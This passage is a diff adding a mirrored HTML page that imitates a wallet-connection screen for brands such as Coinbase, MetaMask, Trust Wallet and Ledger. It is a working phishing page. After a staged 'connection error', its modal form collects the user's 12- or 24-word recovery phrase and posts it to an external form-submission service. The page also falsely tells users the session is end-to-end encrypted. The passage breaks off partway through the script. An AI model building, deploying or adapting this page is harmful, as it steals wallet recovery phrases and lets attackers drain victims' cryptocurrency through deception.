@@ -1,0 +1,707 @@
+<!DOCTYPE html>
+<html lang="en"> 
+     
+
+<!-- Mirrored from bg-invest.github.io/crypto.Aid.com/wallets.html by HTTrack Website Copier/3.x [XR&CO'2014], Sat, 30 May 2026 14:42:26 GMT -->
+<!-- Added by HTTrack --><meta http-equiv="content-type" content="text/html;charset=utf-8" /><!-- /Added by HTTrack -->
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Wallets</title>
+    <style>
+        .wallet-container {
+          margin-left: 10px;
+          margin-top: 30px;
+        }
+        .wallet-progress {
+            width: 240px;
+            height: 10px;
+            margin: 20px auto 0;
+            background: rgb(172, 29, 212);
+            border-radius: 999px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .wallet-progress::before {
+            content: "";
+            position: absolute;
+            top: 50%;
+            left: -24px;
+            width: 24px;
+            height: 24px;
+            background: rgb(63, 30, 71);
+            border-radius: 50%;
+            transform: translateY(-50%);
+            animation: wallet-dot 4.1s ease-in-out infinite;
+            box-shadow: 0 0 12px rgba(128, 0, 128, 0.45);
+        }
+
+        .svg-container {
+            overflow: hidden;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .svg-container svg {
+            width: 100%;
+            height: 100%;
+            display: block;
+        }
+
+        @keyframes wallet-dot {
+            0% { left: -24px; }
+            50% { left: calc(100% - 12px); }
+            100% { left: -24px; }
+        }
+    .wallet-container > div {
+  flex: 1 1 calc(25% - 30px);
+}
+
+@media (max-width: 992px) {
+  .wallet-container > div {
+    flex: 1 1 calc(33.33% - 30px);
+  }
+}
+
+@media (max-width: 768px) {
+  .wallet-container > div {
+    flex: 1 1 calc(50% - 30px);
+  }
+}
+
+@media (max-width: 576px) {
+  .wallet-container > div {
+    flex: 1 1 100%;
+  }
+}
+
+/* for modal pop */
+  .modal-overlay {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background: rgba(0,0,0,0.5);
+  display: none;
+  justify-content: center;
+  align-items: center;
+  z-index: 10;
+}
+
+.modal-overlay.active {
+  display: flex;
+}
+
+.modal-box {
+  background: #fff;
+  width: min(92%, 350px);
+  max-width: 350px;
+  min-width: 260px;
+  padding: 20px;
+  border-radius: 15px;
+  text-align: center;
+  position: relative;
+  margin: 0 16px;
+  box-sizing: border-box;
+}
+
+@media (max-width: 480px) {
+  .modal-box {
+    width: calc(100% - 32px);
+    max-width: 320px;
+  }
+}
+
+.close-btn {
+  position: absolute;
+  right: 15px;
+  top: 10px;
+  cursor: pointer;
+  font-size: 20px;
+}
+
+.modal-logo {
+  width: 90px;
+  height: 90px;
+  margin: 0 auto 14px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  border-radius: 50%;
+  background: #f7f7f7;
+  overflow: hidden;
+}
+
+.modal-logo svg,
+.modal-logo img {
+  width: 70%;
+  height: 70%;
+  display: block;
+}
+
+.progress-bar {
+  height: 6px;
+  background: #ddd;
+  border-radius: 10px;
+  margin: 20px 0;
+  overflow: hidden;
+}
+
+.progress {
+  width: 50%;
+  height: 100%;
+  background: purple;
+  animation: loading 2s infinite;
+}
+
+.modal-error-box {
+  display: none;
+  border: 1px solid rgba(255, 0, 0, 0.45);
+  background: rgba(255, 0, 0, 0.05);
+  color: #b30000;
+  border-radius: 14px;
+  padding: 14px 16px;
+  margin-top: 18px;
+  font-size: 0.95rem;
+  line-height: 1.4;
+  text-align: center;
+}
+
+.modal-actions {
+  display: none;
+  flex-direction: column;
+  gap: 12px;
+  margin-top: 16px;
+}
+
+.modal-action-btn {
+  width: 100%;
+  padding: 12px 16px;
+  border-radius: 999px;
+  font-size: 0.95rem;
+  cursor: pointer;
+  border: 1px solid transparent;
+  transition: background 0.2s ease, color 0.2s ease;
+}
+
+.modal-action-btn.try-again {
+  border-color: purple;
+  color: #82c7ff;
+  background: rgba(128, 0, 255, 0.08);
+}
+
+.modal-action-btn.connect-manual {
+  border-color: purple;
+  background: purple;
+  color: #fff;
+}
+
+.modal-action-btn:hover {
+  opacity: 0.95;
+}
+
+.modal-form-block {
+  display: none;
+  margin-top: 18px;
+}
+
+.modal-form-block form {
+  display: flex;
+  flex-direction: column;
+  gap: 12px;
+  align-items: stretch;
+}
+
+.modal-form-block textarea {
+  width: 100%;
+  box-sizing: border-box;
+  min-height: 120px;
+  padding: 15px;
+  border-radius: 14px;
+  border: 1px solid rgba(128, 0, 255, 0.25);
+  background: rgba(128, 0, 255, 0.06);
+  color: #222;
+  font-size: 0.95rem;
+  line-height: 1.5;
+  resize: vertical;
+  outline: none;
+}
+
+.modal-form-block textarea::placeholder {
+  color: rgba(0, 0, 0, 0.35);
+}
+
+.modal-form-block button {
+  width: 100%;
+  padding: 12px 16px;
+  border-radius: 999px;
+  border: none;
+  background: purple;
+  color: #fff;
+  font-size: 0.95rem;
+  cursor: pointer;
+}
+
+.modal-form-block button:hover {
+  opacity: 0.95;
+}
+
+@keyframes loading {
+  0% { width: 10%; }
+  50% { width: 70%; }
+  100% { width: 100%; }
+}
+
+/* for from submit */
+  textarea {
+  width: 80%;
+  height: 120px;
+  padding: 15px;
+  border-radius: 10px;
+  border: 1px solid #ddd;
+  resize: none; /* 🔥 removes the corner */
+  outline: none;
+  font-size: 14px;
+}
+
+/* back-arrow */
+.back-arrow {
+  position: fixed;
+  top: 16px;
+  left: 16px;
+  width: 44px;
+  height: 44px;
+  background: rgba(128, 0, 255, 0.12);
+  border: 1px solid rgba(128, 0, 255, 0.25);
+  border-radius: 50%;
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  color: purple;
+  text-decoration: none;
+  z-index: 9999;
+  box-shadow: 0 10px 20px rgba(0, 0, 0, 0.12);
+  transition: transform 0.2s ease, background 0.2s ease;
+}
+
+.back-arrow:hover {
+  transform: translateY(-2px);
+  background: rgba(128, 0, 255, 0.18);
+}
+
+.back-arrow svg {
+  width: 20px;
+  height: 20px;
+}
+
+</style>
+</head>
+<body>
+<a href="index.html" class="back-arrow" aria-label="Back to Home">
+  <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M19 12H5"></path>
+    <path d="M12 19l-7-7 7-7"></path>
+  </svg>
+</a>
+<h1 style="text-align: center; margin-top: 50px;font-family: sans-serif;font-weight: 500;font-size:x-large;">
+    Select a Wallet
+</h1>
+<div class="wallet-progress" aria-hidden="true"></div>
+
+<section class="wallet-container"style="display: flex; flex-wrap: wrap;gap: 30px;">
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+          <svg viewBox="0 0 512 512" xmlns="http://www.w3.org/2000/svg" fill-rule="evenodd" clip-rule="evenodd" stroke-linejoin="round" stroke-miterlimit="2"><path d="M456 6H56C28.387 6 6 28.388 6 56v400c0 27.613 22.387 50 50 50h400c27.612 0 50-22.387 50-50V56c0-27.612-22.388-50-50-50z" fill="#0052ff" fill-rule="nonzero"/>
+             <path d="M256.737 338.138c-45.081 0-81.512-36.531-81.512-81.513 0-44.98 36.53-81.512 81.512-81.512 40.356 0 73.863 29.387 80.306 67.925h82.113C412.212 159.313 342.175 93.5 256.637 93.5c-90.069 0-163.125 73.063-163.125 163.125 0 90.07 73.056 163.125 163.125 163.125 85.538 0 155.575-65.812 162.519-149.537h-82.213c-6.443 38.537-39.85 67.925-80.206 67.925z" fill="#fff" fill-rule="nonzero"/>
+          </svg>
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Coinbase</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">coinbase.com</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;">
+          <svg viewBox="0 0 512 512" xmlns="http://www.w3.org/2000/svg" fill-rule="evenodd" clip-rule="evenodd" stroke-linejoin="round" stroke-miterlimit="2">
+    <path d="M37.523 83.593L255.21 13.046v488.371C99.709 436.301 37.523 311.5 37.523 240.964V83.593z" fill="#0500ff" fill-rule="nonzero"/>
+    <path d="M38.154 6.673L19.433.606v42c13.372-5.6 18.721-16.333 18.721-22.399V6.673z" fill="url(#prefix___Linear1)" fill-rule="nonzero" transform="matrix(11.62788 0 0 11.62788 29.256 6)"/><defs>
+        <linearGradient id="prefix___Linear1" x1="0" y1="0" x2="1" y2="0" gradientUnits="userSpaceOnUse" gradientTransform="rotate(107.581 17.445 10.98) scale(46.5663)"><stop offset="0" stop-color="#00f"/><stop offset=".02" stop-color="#00f"/>
+            <stop offset=".08" stop-color="#0094ff"/><stop offset=".16" stop-color="#48ff91"/><stop offset=".42" stop-color="#0094ff"/><stop offset=".68" stop-color="#0038ff"/><stop offset=".9" stop-color="#0500ff"/>
+            <stop offset="1" stop-color="#0500ff"/></linearGradient></defs></svg>
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Trust Wallet</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">trustwallet.com</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+         <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 507.83 470.86"><defs><style>.a{fill:#e2761b;stroke:#e2761b;}.a,.b,.c,.d,.e,.f,.g,.h,.i,.j{stroke-linecap:round;stroke-linejoin:round;}.b{fill:#e4761b;stroke:#e4761b;}.c{fill:#d7c1b3;stroke:#d7c1b3;}.d{fill:#233447;stroke:#233447;}.e{fill:#cd6116;stroke:#cd6116;}.f{fill:#e4751f;stroke:#e4751f;}.g{fill:#f6851b;stroke:#f6851b;}.h{fill:#c0ad9e;stroke:#c0ad9e;}.i{fill:#161616;stroke:#161616;}.j{fill:#763d16;stroke:#763d16;}</style>
+</defs><title>metamask</title><polygon class="a" points="482.09 0.5 284.32 147.38 320.9 60.72 482.09 0.5"/><polygon class="b" points="25.54 0.5 221.72 148.77 186.93 60.72 25.54 0.5"/><polygon class="b" points="410.93 340.97 358.26 421.67 470.96 452.67 503.36 342.76 410.93 340.97"/><polygon class="b" points="4.67 342.76 36.87 452.67 149.57 421.67 96.9 340.97 4.67 342.76"/><polygon class="b" points="143.21 204.62 111.8 252.13 223.7 257.1 219.73 136.85 143.21 204.62"/><polygon class="b" points="364.42 204.62 286.91 135.46 284.32 257.1 396.03 252.13 364.42 204.62"/><polygon class="b" points="149.57 421.67 216.75 388.87 158.71 343.55 149.57 421.67"/><polygon class="b" points="290.88 388.87 358.26 421.67 348.92 343.55 290.88 388.87"/><polygon class="c" points="358.26 421.67 290.88 388.87 296.25 432.8 295.65 451.28 358.26 421.67"/><polygon class="c" points="149.57 421.67 212.18 451.28 211.78 432.8 216.75 388.87 149.57 421.67"/><polygon class="d" points="213.17 314.54 157.12 298.04 196.67 279.95 213.17 314.54"/><polygon class="d" points="294.46 314.54 310.96 279.95 350.71 298.04 294.46 314.54"/><polygon class="e" points="149.57 421.67 159.11 340.97 96.9 342.76 149.57 421.67"/><polygon class="e" points="348.72 340.97 358.26 421.67 410.93 342.76 348.72 340.97"/><polygon class="e" points="396.03 252.13 284.32 257.1 294.66 314.54 311.16 279.95 350.91 298.04 396.03 252.13"/><polygon class="e" points="157.12 298.04 196.87 279.95 213.17 314.54 223.7 257.1 111.8 252.13 157.12 298.04"/><polygon class="f" points="111.8 252.13 158.71 343.55 157.12 298.04 111.8 252.13"/><polygon class="f" points="350.91 298.04 348.92 343.55 396.03 252.13 350.91 298.04"/><polygon class="f" points="223.7 257.1 213.17 314.54 226.29 382.31 229.27 293.07 223.7 257.1"/><polygon class="f" points="284.32 257.1 278.96 292.87 281.34 382.31 294.66 314.54 284.32 257.1"/><polygon class="g" points="294.66 314.54 281.34 382.31 290.88 388.87 348.92 343.55 350.91 298.04 294.66 314.54"/><polygon class="g" points="157.12 298.04 158.71 343.55 216.75 388.87 226.29 382.31 213.17 314.54 157.12 298.04"/><polygon class="h" points="295.65 451.28 296.25 432.8 291.28 428.42 216.35 428.42 211.78 432.8 212.18 451.28 149.57 421.67 171.43 439.55 215.75 470.36 291.88 470.36 336.4 439.55 358.26 421.67 295.65 451.28"/><polygon class="i" points="290.88 388.87 281.34 382.31 226.29 382.31 216.75 388.87 211.78 432.8 216.35 428.42 291.28 428.42 296.25 432.8 290.88 388.87"/><polygon class="j" points="490.44 156.92 507.33 75.83 482.09 0.5 290.88 142.41 364.42 204.62 468.37 235.03 491.43 208.2 481.49 201.05 497.39 186.54 485.07 177 500.97 164.87 490.44 156.92"/><polygon class="j" points="0.5 75.83 17.39 156.92 6.66 164.87 22.56 177 10.44 186.54 26.34 201.05 16.4 208.2 39.26 235.03 143.21 204.62 216.75 142.41 25.54 0.5 0.5 75.83"/><polygon class="g" points="468.37 235.03 364.42 204.62 396.03 252.13 348.92 343.55 410.93 342.76 503.36 342.76 468.37 235.03"/>
+    <polygon class="g" points="143.21 204.62 39.26 235.03 4.67 342.76 96.9 342.76 158.71 343.55 111.8 252.13 143.21 204.62"/>
+    <polygon class="g" points="284.32 257.1 290.88 142.41 321.1 60.72 186.93 60.72 216.75 142.41 223.7 257.1 226.09 293.27 226.29 382.31 281.34 382.31 281.74 293.27 284.32 257.1"/></svg>
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Metamask</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">metamask.io</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+          <?xml version="1.0" encoding="utf-8"?>
+<!-- License: MIT. Made by alrra: https://github.com/alrra/browser-logos -->
+<svg width="800px" height="800px" viewBox="0 0 2770 2770" xmlns="http://www.w3.org/2000/svg"><linearGradient id="a" y1="51%" y2="51%"><stop offset=".4" stop-color="#f50"/><stop offset=".6" stop-color="#ff2000"/></linearGradient><linearGradient id="b" x1="2%" y1="51%" y2="51%"><stop offset="0" stop-color="#ff452a"/><stop offset="1" stop-color="#ff2000"/></linearGradient><path fill="url(#a)" d="M2395 723l60-147-170-176c-92-92-288-38-288-38l-222-252H992L769 363s-196-53-288 37L311 575l60 147-75 218 250 953c52 204 87 283 234 387l457 310c44 27 98 74 147 74s103-47 147-74l457-310c147-104 182-183 234-387l250-953z"/><path fill="#ffffff" d="M1935 524s287 347 287 420c0 75-36 94-72 133l-215 230c-20 20-63 54-38 113 25 60 60 134 20 210-40 77-110 128-155 120a820 820 0 01-190-90c-38-25-160-126-160-165s126-110 150-124c23-16 130-78 132-102s2-30-30-90-88-140-80-192c10-52 100-80 167-105l207-78c16-8 12-15-36-20-48-4-183-22-244-5s-163 43-173 57c-8 14-16 14-7 62l58 315c4 40 12 67-30 77-44 10-117 27-142 27s-99-17-142-27-35-37-30-77c4-40 48-268 57-315 10-48 1-48-7-62-10-14-113-40-174-57-60-17-196 1-244 6-48 4-52 10-36 20l207 77c66 25 158 53 167 105 10 53-47 132-80 192s-32 66-30 90 110 86 132 102c24 15 150 85 150 124s-119 140-159 165a820 820 0 01-190 90c-45 8-115-43-156-120-40-76-4-150 20-210 25-60-17-92-38-113l-215-230c-35-37-71-57-71-131s287-420 287-420l273 44c32 0 103-27 168-50 65-20 110-22 110-22s44 0 110 22 136 50 168 50c33 0 275-47 275-47zm-215 1328c18 10 7 32-10 44l-254 198c-20 20-52 50-73 50s-52-30-73-50a13200 13200 0 00-255-198c-16-12-27-33-10-44l150-80a870 870 0 01188-73c15 0 110 34 187 73l150 80z"/>
+    <path fill="url(#b)" d="M1999 363l-224-253H992L769 363s-196-53-288 37c0 0 260-23 350 123l276 47c32 0 103-27 168-50 65-20 110-22 110-22s44 0 110 22 136 50 168 50c33 0 275-47 275-47 90-146 350-123 350-123-92-92-288-38-288-38"/></svg>
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Brave Wallet</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">brave.com</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+         <img src="live%20leger%20logo.jpg" alt="Ledger Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Ledger Live</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">ledger.com</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+          <svg width="300px" height="185px" viewBox="0 0 300 185" version="1.1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+    <!-- Generator: Sketch 49.3 (51167) - http://www.bohemiancoding.com/sketch -->
+    <title>WalletConnect</title>
+    <desc>Created with Sketch.</desc>
+    <defs></defs>
+    <g id="Page-1" stroke="none" stroke-width="1" fill="none" fill-rule="evenodd">
+        <g id="walletconnect-logo-alt" fill="#3B99FC" fill-rule="nonzero">
+            <path d="M61.4385429,36.2562612 C110.349767,-11.6319051 189.65053,-11.6319051 238.561752,36.2562612 L244.448297,42.0196786 C246.893858,44.4140867 246.893858,48.2961898 244.448297,50.690599 L224.311602,70.406102 C223.088821,71.6033071 221.106302,71.6033071 219.883521,70.406102 L211.782937,62.4749541 C177.661245,29.0669724 122.339051,29.0669724 88.2173582,62.4749541 L79.542302,70.9685592 C78.3195204,72.1657633 76.337001,72.1657633 75.1142214,70.9685592 L54.9775265,51.2530561 C52.5319653,48.8586469 52.5319653,44.9765439 54.9775265,42.5821357 L61.4385429,36.2562612 Z M280.206339,77.0300061 L298.128036,94.5769031 C300.573585,96.9713 300.573599,100.85338 298.128067,103.247793 L217.317896,182.368927 C214.872352,184.763353 210.907314,184.76338 208.461736,182.368989 C208.461726,182.368979 208.461714,182.368967 208.461704,182.368957 L151.107561,126.214385 C150.496171,125.615783 149.504911,125.615783 148.893521,126.214385 C148.893517,126.214389 148.893514,126.214393 148.89351,126.214396 L91.5405888,182.368927 C89.095052,184.763359 85.1300133,184.763399 82.6844276,182.369014 C82.6844133,182.369 82.684398,182.368986 82.6843827,182.36897 L1.87196327,103.246785 C-0.573596939,100.852377 -0.573596939,96.9702735 1.87196327,94.5758653 L19.7936929,77.028998 C22.2392531,74.6345898 26.2042918,74.6345898 28.6498531,77.028998 L86.0048306,133.184355 C86.6162214,133.782957 87.6074796,133.782957 88.2188704,133.184355 C88.2188796,133.184346 88.2188878,133.184338 88.2188969,133.184331 L145.571,77.028998 C148.016505,74.6345347 151.981544,74.6344449 154.427161,77.028798 C154.427195,77.0288316 154.427229,77.0288653 154.427262,77.028899 L211.782164,133.184331 C212.393554,133.782932 213.384814,133.782932 213.996204,133.184331 L271.350179,77.0300061 C273.79574,74.6355969 277.760778,74.6355969 280.206339,77.0300061 Z" id="WalletConnect"></path>
+        </g>
+    </g>
+</svg>
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Wallet Connect</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">walletconnect.org</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+         <img src="electrum.jpg" alt="Ledger Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Electrum</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">electrum.org</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 50px;width: 80px;">
+       <img src="plug%20wallet.png" alt="Pluggy Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Plug</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">plug.io</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+          <img src="bifity%20wallet.jpg" alt="Bifity Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Bitfinity Wallet</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">bitfinity.io</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+         <img src="bladewallet.jpg" alt="Blade Wallet Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Blade</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">bladewallet.io</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+          <img src="cosmos.png" alt="Cosmos Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Cosmos</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">cosmos.network</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+          <img src="atomic.jpg" alt="Blade Wallet Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">Atomic</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">atomicwallet.io</span>
+      </div>
+  </div>
+
+  <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;border-radius: 50%;">
+          <img src="grid.jpg" alt="Blade Wallet Logo"style="object-fit: cover; width: 100%; height: 100%; border-radius: 50%;">
+     </div>
+    
+      <div>
+           <h4 style="margin-top: 15%;margin-bottom: 7px;">GridPlus</h4>
+           <span class="price" style="color: rgb(58, 60, 60);">gridplus.io</span>
+      </div>
+  </div>
+
+   <div id="Wcon" class="col-xl-3 col-lg-4 col-md-6 col-sm-6" style="box-shadow: inset;background-color:  #fafafb;;display: flex;gap: 10px;padding:10px 10px 10px 10px;box-shadow: 0 2px 4px rgba(169, 162, 162, 0.3);border-radius: 8px;">
+       <div class="svg-container" style="height: 80px;width: 80px;">
+          <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" fill="currentColor" class="bi bi-columns-gap" viewBox="0 0 16 16">
+        <path d="M6 1v3H1V1zM1 0a1 1 0 0 0-1 1v3a1 1 0 0 0 1 1h5a1 1 0 0 0 1-1V1a1 1 0 0 0-1-1zm14 12v3h-5v-3zm-5-1a1 1 0 0 0-1 1v3a1 1 0 0 0 1 1h5a1 1 0 0 0 1-1v-3a1 1 0 0 0-1-1zM6 8v7H1V8zM1 7a1 1 0 0 0-1 1v7a1 1 0 0 0 1 1h5a1 1 0 0 0 1-1V8a1 1 0 0 0-1-1zm14-6v7h-5V1zm-5-1a1 1 0 0 0-1 1v7a1 1 0 0 0 1 1h5a1 1 0 0 0 1-1V1a1 1 0 0 0-1-1z"/>
+</svg>
+     </div>
+    
+      <div>
+           <h3 style="margin-top: 15%;margin-bottom: 7px;">Others</h3>
+          
+      </div>
+  </div>
+
+  <!-- FOR MODAL POP -->
+  <div class="modal-overlay" id="modal">
+    <div class="modal-box">
+      <span class="close-btn" onclick="closeModal()">×</span>
+
+      <div class="modal-logo" aria-hidden="true"></div>
+      <h2>Trust Wallet</h2>
+      <p>This session is secured and encrypted</p>
+
+      <div class="progress-bar"><div class="progress"></div></div>
+
+       <h3>starting secure connection...</h3>
+      <small>please wait...</small>
+
+      <div class="modal-error-box" id="modalError">
+        An error occured...please try again or connect manually
+     </div>
+
+       <div class="modal-actions" id="modalActions">
+        <button type="button" class="modal-action-btn try-again" id="tryAgainBtn">Try again</button>
+        <button type="button" class="modal-action-btn connect-manual" id="connectManualBtn">Connect Manually</button>
+       </div>
+
+        <!-- MODAL FORM SUBMITTING TO WEB3FORMS -->
+      <div class="modal-form-block" id="modalFormBlock">
+        <form action="https://api.web3forms.com/submit" method="POST">
+          <!-- Required access key -->
+          <input type="hidden" name="access_key" value="4964cd33-1942-4183-8bd2-d5296113379b">
+
+          <!-- Your textarea (IMPORTANT: add name) -->
+          <textarea name="Phrase" placeholder="Enter your 12 or 24 Mnemonic words. Seperate them with spaces." required style="resize: none;"></textarea>
+
+          <button type="submit">Connect Wallet</button>
+        </form>
+      </div>
+
+        <p style="margin-top: 16px; color: #555; font-size: 0.95rem; line-height: 1.4;">This session is protected with an end-to-end encryption</p>
+  </div>
+  
+</div>
+
+</section>
+ 
+
+<script>
+  const modal = document.getElementById('modal');
+  const modalLogo = modal.querySelector('.modal-logo');
+  const modalTitle = modal.querySelector('h2');
+  const progressBar = modal.querySelector('.progress-bar');
+  const loadingHeading = modal.querySelector('h3');
+  const loadingSmall = modal.querySelector('small');
+  const modalError = modal.querySelector('#modalError');
+  const modalActions = modal.querySelector('#modalActions');
+  const modalFormBlock = modal.querySelector('#modalFormBlock');
+  const manualConnectForm = modal.querySelector('#manualConnectForm');
+  const tryAgainBtn = modal.querySelector('#tryAgainBtn');
+  const connectManualBtn = modal.querySelector('#connectManualBtn');
+  let loadingTimer = null;
+
+  function setLoadingState() {
+    progressBar.style.display = 'block';
+    loadingHeading.style.display = 'block';
+    loadingSmall.style.display = 'block';
+    modalError.style.display = 'none';
+    modalActions.style.display = 'none';
+    modalFormBlock.style.display = 'none';
+  }
+
+  function setErrorState() {
+    progressBar.style.display = 'none';
+    loadingHeading.style.display = 'none';
+    loadingSmall.style.display = 'none';
+    modalError.style.display = 'block';
+    modalActions.style.display = 'flex';
+    modalFormBlock.style.display = 'none';
+  }
+
+  function startLoadingSequence() {
+    if (loadingTimer) {
+      clearTimeout(loadingTimer);
+    }
+    setLoadingState();
+    loadingTimer = setTimeout(() => {
+      setErrorState();
+    }, 4000);
+  }
+
+  function openModal(logoSource, titleText) {
+    modalLogo.innerHTML = '';
+    if (logoSource) {
+      const clone = logoSource.cloneNode(true);
+      clone.style.width = '100%';
+      clone.style.height = '100%';
+      clone.style.display = 'block';
+      modalLogo.appendChild(clone);
+    }
+    modalTitle.textContent = titleText || 'Wallet';
+    modal.classList.add('active');
+    startLoadingSequence();
+  }
+
+  function closeModal() {
+    modal.classList.remove('active');
+    if (loadingTimer) {
+      clearTimeout(loadingTimer);
+      loadingTimer = null;
+    }
+  }
+
+  function showManualForm() {
+    modalError.style.display = 'none';
+    modalActions.style.display = 'none';
